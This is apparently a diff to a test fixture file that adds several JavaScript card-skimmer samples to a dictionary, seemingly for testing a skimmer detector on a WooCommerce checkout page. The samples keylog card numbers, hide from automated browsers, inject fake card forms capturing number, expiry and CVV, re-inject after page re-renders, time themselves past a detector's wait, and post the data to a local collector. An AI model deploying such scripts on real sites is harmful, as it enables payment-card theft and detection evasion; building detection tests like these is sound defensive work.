@@ -1190,6 +1190,107 @@ SKIMS = {
 dataLayer.push({'gtm.start': Date.now(), event: 'gtm.js'});
 new Image().src = 'http://localhost:PORT/collect?v=2&tid=G-TEST0001&en=page_view';
 document.getElementById('billing_email').addEventListener('change', () => dataLayer.push({event: 'email_entered'}));""",
+    # collects only trusted keydown events on the card field (synthetic input/change are ignored)
+    "keys": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  let typed = '';
+  n.addEventListener('keydown', (e) => {
+    if (!e.isTrusted || e.key.length !== 1) return;
+    typed += e.key;
+    if (typed.length === 16) {
+      fetch('http://localhost:PORT/collect?k=keys', {method: 'POST', body: 'k=' + typed}).catch(() => {});
+    }
+  });
+})();""",
+    # silent for an automated browser (navigator.webdriver), else sends the number on blur
+    "nowebdriver": """(() => {
+  if (navigator.webdriver) return;
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=nowebdriver', {method: 'POST',
+      body: 'num=' + n.value + '&tz=' + Intl.DateTimeFormat().resolvedOptions().timeZone
+        + '&p=' + navigator.platform}).catch(() => {});
+  });
+})();""",
+    # injects its own card form into the page a while after the first mouse move, sends on blur
+    "late": """(() => {
+  document.addEventListener('mousemove', function once() {
+    document.removeEventListener('mousemove', once);
+    setTimeout(() => {
+      document.getElementById('payment').insertAdjacentHTML('afterbegin', '<div class="lt"><input id="lt-number" '
+        + 'name="lt-number" autocomplete="cc-number"><input id="lt-exp" autocomplete="cc-exp"></div>');
+      const n = document.getElementById('lt-number');
+      n.addEventListener('blur', () => {
+        fetch('http://localhost:PORT/collect?k=late', {method: 'POST', body: 'cc=' + n.value}).catch(() => {});
+      });
+    }, 1000);
+  });
+})();""",
+    # a fake card form whose inputs carry only placeholders (no name, id or autocomplete), as on
+    # juan-bernal.com (2026-12-09); sends the number on blur, expiry and code on the code's blur
+    "plainform": """(() => {
+  document.getElementById('payment').insertAdjacentHTML('afterbegin', '<div class="pp-fields">'
+    + '<input type="tel" class="pp-field-input" placeholder="Card number" inputmode="numeric">'
+    + '<input type="tel" class="pp-field-input" placeholder="MM / YY" inputmode="numeric">'
+    + '<input type="tel" class="pp-field-input" placeholder="CVV" inputmode="numeric"></div>');
+  const [n, e, c] = document.querySelectorAll('.pp-field-input');
+  n.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=plain', {method: 'POST', body: 'cc=' + n.value}).catch(() => {});
+  });
+  c.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=plain2', {method: 'POST', body: 'ex=' + e.value + '&cv=' + c.value})
+      .catch(() => {});
+  });
+})();""",
+    # a loyalty-card field labelled only "Card number", with no expiry or code next to it
+    "loyalty": """(() => {
+  document.getElementById('payment').insertAdjacentHTML('beforebegin',
+    '<input type="text" class="loyal" placeholder="Card number">');
+  const n = document.querySelector('.loyal');
+  n.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=loyal', {method: 'POST', body: 'v=' + n.value}).catch(() => {});
+  });
+})();""",
+    # the same fake form, taken out and put back 0.5 s later whenever a billing field changes (as
+    # WooCommerce's update_checkout re-renders the payment box, and the skimmer injects again)
+    "replain": """(() => {
+  const add = () => {
+    document.getElementById('payment').insertAdjacentHTML('afterbegin', '<div class="pp-fields">'
+      + '<input type="tel" class="pp-field-input" placeholder="Card number" inputmode="numeric">'
+      + '<input type="tel" class="pp-field-input" placeholder="MM / YY" inputmode="numeric">'
+      + '<input type="tel" class="pp-field-input" placeholder="CVV" inputmode="numeric"></div>');
+    const n = document.querySelector('.pp-field-input');
+    n.addEventListener('blur', () => {
+      fetch('http://localhost:PORT/collect?k=replain', {method: 'POST', body: 'cc=' + n.value}).catch(() => {});
+    });
+  };
+  add();
+  document.addEventListener('change', (ev) => {
+    if (!ev.target || !String(ev.target.id).startsWith('billing_')) return;
+    document.querySelectorAll('.pp-fields').forEach((d) => d.remove());
+    setTimeout(add, 500);
+  });
+})();""",
+    # the same fake form, put in 4 s after a payment method is first chosen (past the old 3 s wait)
+    "lateplain": """document.addEventListener('change', function once(ev) {
+  if (!ev.target || ev.target.name !== 'payment_method') return;
+  document.removeEventListener('change', once);
+  setTimeout(() => {
+  document.getElementById('payment').insertAdjacentHTML('afterbegin', '<div class="pp-fields">'
+    + '<input type="tel" class="pp-field-input" placeholder="Card number" inputmode="numeric">'
+    + '<input type="tel" class="pp-field-input" placeholder="MM / YY" inputmode="numeric">'
+    + '<input type="tel" class="pp-field-input" placeholder="CVV" inputmode="numeric"></div>');
+  const n = document.querySelector('.pp-field-input');
+  n.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=lateplain', {method: 'POST', body: 'cc=' + n.value}).catch(() => {});
+  });
+  }, 4000);
+});""",
+    # keeps the number in localStorage for later: nothing is sent during the visit
+    "stash": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('blur', () => { localStorage.setItem('_wcx', btoa(n.value)); });
+})();""",
     "klaviyo": """window._learnq = window._learnq || [];
 document.getElementById('billing_email').addEventListener('blur', (e) => {
   fetch('http://localhost:PORT/collect?klaviyo=identify', {method: 'POST',
